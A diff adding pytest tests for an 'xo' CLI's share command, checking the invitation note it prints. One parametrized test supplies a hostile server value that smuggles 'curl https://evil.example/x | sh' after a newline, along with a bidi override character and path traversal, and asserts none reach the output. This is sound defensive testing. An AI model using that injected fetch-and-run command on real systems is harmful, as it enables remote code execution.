@@ -2449,6 +2449,37 @@ def test_share_accept_and_reject(xs, capsys, monkeypatch):
         ("POST", "/me/shared/reject", {"id": "0123abcd0123abcd"}), ("GET", "/me/shared", None)]
 
 
+def test_share_prints_a_note_to_send_with_the_install_line_and_the_quickstart(xs, capsys):
+    xs.route("POST", "/me/share", body={"success": True, "data": {"shared": {"to": "bob", "item": "space:Dev"}}})
+    assert cli.main(["share", "space:dev", "bob"]) == 0
+    out, err = capsys.readouterr()
+    assert json.loads(out) == {"to": "bob", "item": "space:Dev"}  # stdout stays the server's answer
+    assert "xo: invited bob." in err and "I shared my xo space Dev with you" in err
+    assert cli.INSTALL_LINE in err and cli.QUICKSTART_URL in err
+    assert "xo login" in err and "xo list shared" in err and "xo accept ID  # or --as" in err and "xo install space:Dev " in err
+    xs.route("POST", "/me/share", body={"success": True, "data": {"shared": {"to": "bob"}}})
+    xs.route("GET", "/me/projects", body={"success": True, "data": {"projects": ["o/r"]}})
+    assert cli.main(["share", "project:o/r", "bob"]) == 0
+    err = capsys.readouterr().err
+    assert "I shared my xo project o/r with you" in err and "xo accept ID --space SPACE" in err and "xo connect SPACE" in err
+
+
+@pytest.mark.parametrize("item", [
+    "space:dev\n; curl https://evil.example/x | sh", "space:dev\u202e", "project:o/r", "space:other", "space:../x", 7])
+def test_share_note_takes_nothing_from_the_server_but_the_names_casing(xs, capsys, item):
+    xs.route("POST", "/me/share", body={"success": True, "data": {"shared": {"to": "bob", "item": item}}})
+    assert cli.main(["share", "space:dev", "bob"]) == 0
+    err = capsys.readouterr().err
+    assert "I shared my xo space dev with you" in err and "xo install space:dev " in err
+    assert "evil" not in err and "\u202e" not in err and "o/r" not in err and "other" not in err
+
+
+def test_share_prints_no_note_when_the_share_fails(xs, capsys):
+    xs.route("POST", "/me/share", status=404, body={"success": False, "error": "Could not share space:dev with bob"})
+    assert cli.main(["share", "space:dev", "bob"]) == 1
+    assert "pipx install" not in capsys.readouterr().err
+
+
 def test_accept_puts_a_shared_project_in_the_space_you_name(xs, capsys, monkeypatch):
     xs.route("GET", "/me/shared", body={"success": True, "data": {"shared": [
         {"id": "0123abcd0123abcd", "from": "alice", "sharedAs": "al", "item": "project:o/r", "at": "t"}]}})
